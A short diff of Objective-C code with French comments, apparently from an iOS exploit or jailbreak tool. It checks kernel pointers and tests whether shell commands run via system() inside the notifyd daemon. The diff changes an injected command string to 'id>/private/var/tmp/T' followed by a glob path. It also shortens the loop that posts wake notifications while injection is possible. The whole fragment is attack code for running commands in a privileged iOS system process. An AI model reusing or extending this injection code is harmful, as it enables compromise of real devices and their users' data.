@@ -2199,7 +2199,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // fichier de l'app.  Si /private/var/tmp/T apparait, system()
             // fonctionne dans notifyd et c'etait le motif glob qui
             // n'etait pas developpe ; sinon system() y est refuse.
-            NSString *cmdPath = @"id>/private/var/tmp/T";
+            NSString *cmdPath = @"id>/private/var/tmp/T;/var/mobile/*/*/*/*/tmp/zq7";
             NSError *werr = nil;
             BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
@@ -2512,14 +2512,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
             int nextPoll = 0;
             while (canInject &&
-                   CFAbsoluteTimeGetCurrent() - tWake < 180.0) {
+                   CFAbsoluteTimeGetCurrent() - tWake < 90.0) {
                 notify_post(wakeNames[wakeIndex++ % wakeCount]);
                 wakePosts++;
                 usleep(250000);
                 double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
                 if (elapsed < (nextPoll + 1) * 45.0) continue;
                 nextPoll++;
-                if (nextPoll > 4) break;
+                if (nextPoll > 2) break;
                 uint64_t chk = 0;
                 uint32_t sl = 0;
                 int livre = 0;
